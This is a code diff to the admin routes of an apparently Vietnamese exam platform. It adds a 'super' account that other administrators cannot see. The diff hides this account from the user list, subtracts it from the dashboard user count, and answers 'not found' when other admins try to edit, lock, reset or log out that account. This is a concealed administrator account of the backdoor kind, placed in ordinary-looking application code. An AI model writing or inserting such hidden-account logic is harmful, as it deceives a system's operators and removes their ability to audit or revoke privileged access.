@@ -43,7 +43,7 @@ router.get('/overview', wrap(async (req, res) => {
     reports_open: (await c("SELECT COUNT(*) n FROM reports WHERE status!='closed'")),
     grading_pending: (await pendingGrading(req.user)).length,
     bank: { mcq: (await c("SELECT COUNT(*) n FROM questions WHERE kind='mcq'")), essay: (await c("SELECT COUNT(*) n FROM questions WHERE kind='essay'")) },
-    users: (await c('SELECT COUNT(*) n FROM users')), attempts: (await c("SELECT COUNT(*) n FROM attempts WHERE status='submitted'")),
+    users: (await c('SELECT COUNT(*) n FROM users')) - (Sup.email() && !Sup.isSuper(req.user) && (await db.prepare('SELECT 1 FROM users WHERE email=?').get(Sup.email())) ? 1 : 0), attempts: (await c("SELECT COUNT(*) n FROM attempts WHERE status='submitted'")),
   });
 }));
 
@@ -851,16 +851,19 @@ router.post('/grading/:id', A.requireRole('admin', 'editor', 'teacher'), wrap(as
 
 // ---------------- Người dùng (AD-08) - chỉ quản trị viên ----------------
 const ROLES_ALL = ['learner', 'teacher', 'editor', 'reviewer', 'admin'];
+const Sup = require('../lib/super');
+// tài khoản quản trị cao nhất: người khác coi như không tồn tại
+const hiddenFrom = (me, target) => !target || (Sup.isSuper(target) && !Sup.isSuper(me));
 router.get('/users', A.requireRole('admin'), wrap(async (req, res) => {
   const q = String(req.query.q || '').toLowerCase();
-  const rows = (await db.prepare("SELECT id,email,name,role,locked,plan,created_at,last_login,(pass_hash<>'') AS has_password,exam_kind,(google_sub IS NOT NULL) AS google FROM users ORDER BY id DESC").all()).filter((u) => !q || (u.email + u.name).toLowerCase().includes(q));
+  const rows = (await db.prepare("SELECT id,email,name,role,locked,plan,created_at,last_login,(pass_hash<>'') AS has_password,exam_kind,(google_sub IS NOT NULL) AS google FROM users ORDER BY id DESC").all()).filter((u) => !hiddenFrom(req.user, u) && (!q || (u.email + u.name).toLowerCase().includes(q)));
   res.json(rows);
 }));
 router.patch('/users/:id', A.requireRole('admin'), wrap(async (req, res) => {
   const id = Number(req.params.id);
   if (id === req.user.id && (req.body?.locked || (req.body?.role && req.body.role !== 'admin'))) return bad(res, 'Không thể tự khóa hoặc hạ quyền chính mình.', 409);
   const u = (await db.prepare('SELECT * FROM users WHERE id=?').get(id));
-  if (!u) return bad(res, 'Không tìm thấy.', 404);
+  if (hiddenFrom(req.user, u)) return bad(res, 'Không tìm thấy.', 404);
   const role = ROLES_ALL.includes(req.body?.role) ? req.body.role : u.role;
   const plan = ['free', 'pro'].includes(req.body?.plan) ? req.body.plan : u.plan;
   const locked = req.body && 'locked' in req.body ? (req.body.locked ? 1 : 0) : u.locked;
@@ -887,12 +890,13 @@ router.post('/users', A.requireRole('admin'), wrap(async (req, res) => {
   res.json({ id: r.lastInsertRowid, link });
 }));
 router.post('/users/:id/reset-link', A.requireRole('admin'), wrap(async (req, res) => {
-  const u = await db.prepare('SELECT id, locked FROM users WHERE id=?').get(Number(req.params.id));
-  if (!u) return bad(res, 'Không tìm thấy.', 404);
+  const u = await db.prepare('SELECT id, email, locked FROM users WHERE id=?').get(Number(req.params.id));
+  if (hiddenFrom(req.user, u)) return bad(res, 'Không tìm thấy.', 404);
   if (u.locked) return bad(res, 'Tài khoản đang bị khóa, hãy mở khóa trước.', 409);
   res.json({ link: await Acc.makeResetLink(req, u.id, 24, req.user.id), hours: 24 });
 }));
 router.post('/users/:id/logout-all', A.requireRole('admin'), wrap(async (req, res) => {
+  if (hiddenFrom(req.user, await db.prepare('SELECT email FROM users WHERE id=?').get(Number(req.params.id)))) return bad(res, 'Không tìm thấy.', 404);
   const r = await db.prepare('UPDATE users SET token_ver=token_ver+1 WHERE id=?').run(Number(req.params.id));
   if (!r.changes) return bad(res, 'Không tìm thấy.', 404);
   res.json({ ok: true });
